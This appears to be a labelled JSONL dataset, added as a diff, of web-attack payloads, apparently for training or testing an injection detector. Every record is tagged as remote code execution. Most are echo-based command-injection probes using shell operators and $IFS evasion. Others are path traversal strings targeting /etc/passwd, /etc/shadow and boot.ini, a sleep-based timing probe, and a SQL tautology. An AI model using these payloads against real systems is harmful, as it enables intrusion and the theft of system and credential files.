+{"label": "attack", "category": "rce", "payload": "&&echo PSXDYR$((30+29))$(echo PSXDYR)PSXDYR\""}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSBGVLEQ$((60+59))$(echo$IFSBGVLEQ)BGVLEQ&"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSKIZTDU$((42+50))$(echo$IFSKIZTDU)KIZTDU//"}
+{"label": "attack", "category": "rce", "payload": "||echo FKMVVE$((10+58))$(echo FKMVVE)FKMVVE"}
+{"label": "attack", "category": "rce", "payload": "\" or \"a\"=\"a"}
+{"label": "attack", "category": "rce", "payload": "\"|echo HJHZHR$((26+15))$(echo HJHZHR)HJHZHR|"}
+{"label": "attack", "category": "rce", "payload": "|echo VIYOLO$((54+86))$(echo VIYOLO)VIYOLO|"}
+{"label": "attack", "category": "rce", "payload": "\"|echo$IFSEYJFJS$((66+81))$(echo$IFSEYJFJS)EYJFJS\""}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSOKMGIJ$((46+23))$(echo$IFSOKMGIJ)OKMGIJ\\"}
+{"label": "attack", "category": "rce", "payload": "<<"}
+{"label": "attack", "category": "rce", "payload": "& id"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSIMXNSU$((31+19))$(echo$IFSIMXNSU)IMXNSU&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSEYORRP$((46+13))$(echo$IFSEYORRP)EYORRP"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSTZERWA$((97+63))$(echo$IFSTZERWA)TZERWA"}
+{"label": "attack", "category": "rce", "payload": "%"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSVXZGNO$((12+40))$(echo$IFSVXZGNO)VXZGNO\\"}
+{"label": "attack", "category": "rce", "payload": "echo$IFSJEPZHW$((73+73))$(echo$IFSJEPZHW)JEPZHW\""}
+{"label": "attack", "category": "rce", "payload": "/etc/shadow"}
+{"label": "attack", "category": "rce", "payload": "%00../../../../../../etc/passwd"}
+{"label": "attack", "category": "rce", "payload": "||echo ANSBHE$((26+89))$(echo ANSBHE)ANSBHE"}
+{"label": "attack", "category": "rce", "payload": " echo KACUJG$((17+57))$(echo KACUJG)KACUJG&"}
+{"label": "attack", "category": "rce", "payload": "\"||echo WMJGBT$((73+39))$(echo WMJGBT)WMJGBT\\\\"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSLZMNQW$((6+85))$(echo$IFSLZMNQW)LZMNQW\\\\"}
+{"label": "attack", "category": "rce", "payload": "|echo PSOVYF$((34+8))$(echo PSOVYF)PSOVYF&"}
+{"label": "attack", "category": "rce", "payload": "echo AGIYMZ$((69+52))$(echo AGIYMZ)AGIYMZ"}
+{"label": "attack", "category": "rce", "payload": "&&echo JCHUJJ$((46+0))$(echo JCHUJJ)JCHUJJ&"}
+{"label": "attack", "category": "rce", "payload": "&echo MCEEEZ$((59+2))$(echo MCEEEZ)MCEEEZ\\"}
+{"label": "attack", "category": "rce", "payload": "||echo KBFRKR$((35+98))$(echo KBFRKR)KBFRKR"}
+{"label": "attack", "category": "rce", "payload": "&echo DFYQEU$((76+77))$(echo DFYQEU)DFYQEU&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSKOBRCD$((77+43))$(echo$IFSKOBRCD)KOBRCD\""}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSUGIZFE$((95+79))$(echo$IFSUGIZFE)UGIZFE\""}
+{"label": "attack", "category": "rce", "payload": "\"&&echo RKEIHR$((8+8))$(echo RKEIHR)RKEIHR"}
+{"label": "attack", "category": "rce", "payload": "/../../../../../../../../%2A"}
+{"label": "attack", "category": "rce", "payload": "\"\necho QSSUKH$((35+92))$(echo QSSUKH)QSSUKH\\\\"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSYPPVOY$((46+66))$(echo$IFSYPPVOY)YPPVOY|"}
+{"label": "attack", "category": "rce", "payload": "\"|echo$IFSHWGVIM$((90+18))$(echo$IFSHWGVIM)HWGVIM\\\\"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo$IFSTIIXMB$((16+84))$(echo$IFSTIIXMB)TIIXMB&"}
+{"label": "attack", "category": "rce", "payload": "\"||echo$IFSTGMYGU$((64+59))$(echo$IFSTGMYGU)TGMYGU|"}
+{"label": "attack", "category": "rce", "payload": " echo KBNMCF$((63+18))$(echo KBNMCF)KBNMCF"}
+{"label": "attack", "category": "rce", "payload": "&&echo LSCMRZ$((76+36))$(echo LSCMRZ)LSCMRZ|"}
+{"label": "attack", "category": "rce", "payload": "%3C%3F"}
+{"label": "attack", "category": "rce", "payload": "echo$IFSCTYHYD$((2+94))$(echo$IFSCTYHYD)CTYHYD|"}
+{"label": "attack", "category": "rce", "payload": "&echo OXZPGU$((40+61))$(echo OXZPGU)OXZPGU//"}
+{"label": "attack", "category": "rce", "payload": " echo QKJRMZ$((93+3))$(echo QKJRMZ)QKJRMZ&"}
+{"label": "attack", "category": "rce", "payload": "\necho MBVQWK$((48+90))$(echo MBVQWK)MBVQWK"}
+{"label": "attack", "category": "rce", "payload": "\"|echo XTLLDX$((25+20))$(echo XTLLDX)XTLLDX\\"}
+{"label": "attack", "category": "rce", "payload": "&&echo AJIUPP$((67+66))$(echo AJIUPP)AJIUPP\""}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSTLJWZW$((6+13))$(echo$IFSTLJWZW)TLJWZW\""}
+{"label": "attack", "category": "rce", "payload": "\" echo RCJQEC$((82+64))$(echo RCJQEC)RCJQEC\""}
+{"label": "attack", "category": "rce", "payload": "|echo SUVOTB$((44+30))$(echo SUVOTB)SUVOTB\\"}
+{"label": "attack", "category": "rce", "payload": "||echo KXJBTF$((63+25))$(echo KXJBTF)KXJBTF&"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSPKOWIK$((48+16))$(echo$IFSPKOWIK)PKOWIK\\"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSKNHRIG$((80+9))$(echo$IFSKNHRIG)KNHRIG"}
+{"label": "attack", "category": "rce", "payload": "\"&echo MTBNOE$((46+26))$(echo MTBNOE)MTBNOE//"}
+{"label": "attack", "category": "rce", "payload": "&echo QWOBER$((53+15))$(echo QWOBER)QWOBER|"}
+{"label": "attack", "category": "rce", "payload": "echo FVWBKZ$((56+38))$(echo FVWBKZ)FVWBKZ//"}
+{"label": "attack", "category": "rce", "payload": "%7f"}
+{"label": "attack", "category": "rce", "payload": "&&echo FOJNEL$((64+8))$(echo FOJNEL)FOJNEL"}
+{"label": "attack", "category": "rce", "payload": "&echo TBCUEY$((8+42))$(echo TBCUEY)TBCUEY&"}
+{"label": "attack", "category": "rce", "payload": "&echo JCPTZR$((19+12))$(echo JCPTZR)JCPTZR//"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSYIICFW$((82+30))$(echo$IFSYIICFW)YIICFW//"}
+{"label": "attack", "category": "rce", "payload": "\"&echo EHEGZM$((64+33))$(echo EHEGZM)EHEGZM|"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSLRYRKA$((33+67))$(echo$IFSLRYRKA)LRYRKA&"}
+{"label": "attack", "category": "rce", "payload": "echo XOEUCM$((23+30))$(echo XOEUCM)XOEUCM|"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSRSHHHN$((76+74))$(echo$IFSRSHHHN)RSHHHN|"}
+{"label": "attack", "category": "rce", "payload": "&echo JOADAU$((32+46))$(echo JOADAU)JOADAU\""}
+{"label": "attack", "category": "rce", "payload": "||echo TVKSTF$((99+96))$(echo TVKSTF)TVKSTF&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSCNSGBG$((72+11))$(echo$IFSCNSGBG)CNSGBG|"}
+{"label": "attack", "category": "rce", "payload": "&echo CWKFHD$((44+85))$(echo CWKFHD)CWKFHD"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSRVNRNT$((25+8))$(echo$IFSRVNRNT)RVNRNT\""}
+{"label": "attack", "category": "rce", "payload": " echo YPBKYU$((68+53))$(echo YPBKYU)YPBKYU\""}
+{"label": "attack", "category": "rce", "payload": " echo OQWHLF$((94+68))$(echo OQWHLF)OQWHLF&"}
+{"label": "attack", "category": "rce", "payload": "&#000060"}
+{"label": "attack", "category": "rce", "payload": "\"echo$IFSGIZFRE$((56+79))$(echo$IFSGIZFRE)GIZFRE\""}
+{"label": "attack", "category": "rce", "payload": "\"\necho$IFSGUMDYN$((0+81))$(echo$IFSGUMDYN)GUMDYN"}
+{"label": "attack", "category": "rce", "payload": " echo VRYUIC$((62+65))$(echo VRYUIC)VRYUIC//"}
+{"label": "attack", "category": "rce", "payload": "\"&echo CDFCWV$((36+22))$(echo CDFCWV)CDFCWV&"}
+{"label": "attack", "category": "rce", "payload": "||echo OQQCRP$((22+72))$(echo OQQCRP)OQQCRP&"}
+{"label": "attack", "category": "rce", "payload": "echo DINEVC$((57+17))$(echo DINEVC)DINEVC//"}
+{"label": "attack", "category": "rce", "payload": "&&echo ZOUFKS$((71+23))$(echo ZOUFKS)ZOUFKS\""}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSRNWYRS$((8+9))$(echo$IFSRNWYRS)RNWYRS&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSBWATKS$((45+68))$(echo$IFSBWATKS)BWATKS\\\\"}
+{"label": "attack", "category": "rce", "payload": "echo ZZAYTQ$((30+82))$(echo ZZAYTQ)ZZAYTQ&"}
+{"label": "attack", "category": "rce", "payload": "&&echo ZIFPOD$((88+33))$(echo ZIFPOD)ZIFPOD\\\\"}
+{"label": "attack", "category": "rce", "payload": "\"echo$IFSONMQKM$((22+28))$(echo$IFSONMQKM)ONMQKM"}
+{"label": "attack", "category": "rce", "payload": "%21"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSBTZBFI$((26+9))$(echo$IFSBTZBFI)BTZBFI\\\\"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSSSWXIY$((27+62))$(echo$IFSSSWXIY)SSWXIY"}
+{"label": "attack", "category": "rce", "payload": "\"|echo FXXYAL$((38+83))$(echo FXXYAL)FXXYAL//"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSWBIFGE$((67+32))$(echo$IFSWBIFGE)WBIFGE|"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo QYVLPC$((24+55))$(echo QYVLPC)QYVLPC\""}
+{"label": "attack", "category": "rce", "payload": "\"&echo$IFSWGOXEF$((82+13))$(echo$IFSWGOXEF)WGOXEF&"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSNIEFDN$((50+18))$(echo$IFSNIEFDN)NIEFDN&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSRSDEJN$((15+54))$(echo$IFSRSDEJN)RSDEJN|"}
+{"label": "attack", "category": "rce", "payload": "\"&echo YKYSMI$((14+15))$(echo YKYSMI)YKYSMI&"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSSMHPXX$((60+18))$(echo$IFSSMHPXX)SMHPXX//"}
+{"label": "attack", "category": "rce", "payload": " echo XQIFQU$((35+24))$(echo XQIFQU)XQIFQU\""}
+{"label": "attack", "category": "rce", "payload": "||echo CHJQTG$((39+34))$(echo CHJQTG)CHJQTG"}
+{"label": "attack", "category": "rce", "payload": "<?"}
+{"label": "attack", "category": "rce", "payload": " echo PBUFFX$((8+76))$(echo PBUFFX)PBUFFX|"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSGYBOFQ$((1+26))$(echo$IFSGYBOFQ)GYBOFQ//"}
+{"label": "attack", "category": "rce", "payload": "\"||echo FUOMJK$((92+23))$(echo FUOMJK)FUOMJK&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSRNOWIN$((9+87))$(echo$IFSRNOWIN)RNOWIN\\"}
+{"label": "attack", "category": "rce", "payload": "\"echo UFAGYK$((82+39))$(echo UFAGYK)UFAGYK"}
+{"label": "attack", "category": "rce", "payload": "|echo$IFSATHGRY$((94+45))$(echo$IFSATHGRY)ATHGRY\""}
+{"label": "attack", "category": "rce", "payload": "echo$IFSRDFLJS$((32+99))$(echo$IFSRDFLJS)RDFLJS//"}
+{"label": "attack", "category": "rce", "payload": "/..\\../..\\../..\\../..\\../..\\../..\\../etc/passwd"}
+{"label": "attack", "category": "rce", "payload": "|echo YPOSVR$((24+62))$(echo YPOSVR)YPOSVR\""}
+{"label": "attack", "category": "rce", "payload": "\"||echo$IFSXPSNLK$((16+69))$(echo$IFSXPSNLK)XPSNLK//"}
+{"label": "attack", "category": "rce", "payload": "\" echo YKSYRU$((78+80))$(echo YKSYRU)YKSYRU"}
+{"label": "attack", "category": "rce", "payload": "|echo WRHIUR$((44+71))$(echo WRHIUR)WRHIUR//"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSHCFVYN$((99+28))$(echo$IFSHCFVYN)HCFVYN\\"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSCDQGLR$((84+68))$(echo$IFSCDQGLR)CDQGLR&"}
+{"label": "attack", "category": "rce", "payload": "%20$(sleep%2050)"}
+{"label": "attack", "category": "rce", "payload": "\\0"}
+{"label": "attack", "category": "rce", "payload": "echo$IFSIZVWCK$((54+72))$(echo$IFSIZVWCK)IZVWCK"}
+{"label": "attack", "category": "rce", "payload": "/.../.../.../.../.../"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSFQSEMN$((91+33))$(echo$IFSFQSEMN)FQSEMN&"}
+{"label": "attack", "category": "rce", "payload": "..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../..%c0%af../boot.ini"}
+{"label": "attack", "category": "rce", "payload": "|echo IVIYPT$((61+1))$(echo IVIYPT)IVIYPT|"}
+{"label": "attack", "category": "rce", "payload": "||echo YNEGDR$((66+88))$(echo YNEGDR)YNEGDR|"}
+{"label": "attack", "category": "rce", "payload": "echo$IFSSWOEAI$((89+70))$(echo$IFSSWOEAI)SWOEAI"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo PISJQQ$((33+72))$(echo PISJQQ)PISJQQ\\\\"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSVZAWQN$((40+93))$(echo$IFSVZAWQN)VZAWQN|"}
+{"label": "attack", "category": "rce", "payload": "*|"}
+{"label": "attack", "category": "rce", "payload": "\" echo MVAZCZ$((73+52))$(echo MVAZCZ)MVAZCZ\\"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSPYIUYZ$((71+45))$(echo$IFSPYIUYZ)PYIUYZ\\\\"}
+{"label": "attack", "category": "rce", "payload": "\"&echo$IFSQJRCGM$((21+21))$(echo$IFSQJRCGM)QJRCGM//"}
+{"label": "attack", "category": "rce", "payload": "%2500"}
+{"label": "attack", "category": "rce", "payload": "\"&&echo GEOQBM$((28+12))$(echo GEOQBM)GEOQBM\""}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSQLXHQO$((79+66))$(echo$IFSQLXHQO)QLXHQO"}
+{"label": "attack", "category": "rce", "payload": "</foo>"}
+{"label": "attack", "category": "rce", "payload": "..%u2216"}
+{"label": "attack", "category": "rce", "payload": " echo GRYEIF$((54+91))$(echo GRYEIF)GRYEIF&"}
+{"label": "attack", "category": "rce", "payload": "&echo$IFSMONACC$((64+29))$(echo$IFSMONACC)MONACC\""}
+{"label": "attack", "category": "rce", "payload": "\"||echo$IFSZCCTFB$((82+55))$(echo$IFSZCCTFB)ZCCTFB//"}
+{"label": "attack", "category": "rce", "payload": "\necho GOYPAH$((75+21))$(echo GOYPAH)GOYPAH//"}
+{"label": "attack", "category": "rce", "payload": "\"||echo HUGKZQ$((0+67))$(echo HUGKZQ)HUGKZQ\\"}
+{"label": "attack", "category": "rce", "payload": "\"&echo$IFSOUNXWG$((62+52))$(echo$IFSOUNXWG)OUNXWG\\"}
+{"label": "attack", "category": "rce", "payload": "||echo$IFSLPCDFP$((34+63))$(echo$IFSLPCDFP)LPCDFP&"}
+{"label": "attack", "category": "rce", "payload": "|echo HHGNAV$((39+89))$(echo HHGNAV)HHGNAV|"}
+{"label": "attack", "category": "rce", "payload": "&&echo$IFSXGZTXT$((91+40))$(echo$IFSXGZTXT)XGZTXT"}
+{"label": "attack", "category": "rce", "payload": "&&echo CJDFNU$((77+46))$(echo CJDFNU)CJDFNU//"}
+{"label": "attack", "category": "rce", "payload": "\"echo$IFSWDFJWS$((72+66))$(echo$IFSWDFJWS)WDFJWS//"}
+{"label": "attack", "category": "rce", "payload": "\"&echo$IFSPXWAWG$((93+23))$(echo$IFSPXWAWG)PXWAWG"}
+{"label": "attack", "category": "rce", "payload": "&&echo ZEPMBC$((82+3))$(echo ZEPMBC)ZEPMBC&"}
+{"label": "attack", "category": "rce", "payload": "\"|echo BAERUM$((15+78))$(echo BAERUM)BAERUM|"}
+{"label": "attack", "category": "rce", "payload": "&&echo RPUZNC$((77+38))$(echo RPUZNC)RPUZNC//"}
+{"label": "attack", "category": "rce", "payload": "..%255c"}
+{"label": "attack", "category": "rce", "payload": "\"\necho BGHKOM$((19+31))$(echo BGHKOM)BGHKOM//"}
+{"label": "attack", "category": "rce", "payload": "\necho$IFSQSKWMC$((77+87))$(echo$IFSQSKWMC)QSKWMC\""}
+{"label": "attack", "category": "rce", "payload": "\"||echo$IFSTCCUHM$((72+61))$(echo$IFSTCCUHM)TCCUHM//"}
+{"label": "attack", "category": "rce", "payload": "echo VWXGBL$((23+33))$(echo VWXGBL)VWXGBL//"}
+{"label": "attack", "category": "rce", "payload": "&echo TEOUXN$((44+11))$(echo TEOUXN)TEOUXN|"}
+{"label": "attack", "category": "rce", "payload": "&echo GZHQMB$((76+23))$(echo GZHQMB)GZHQMB\""}
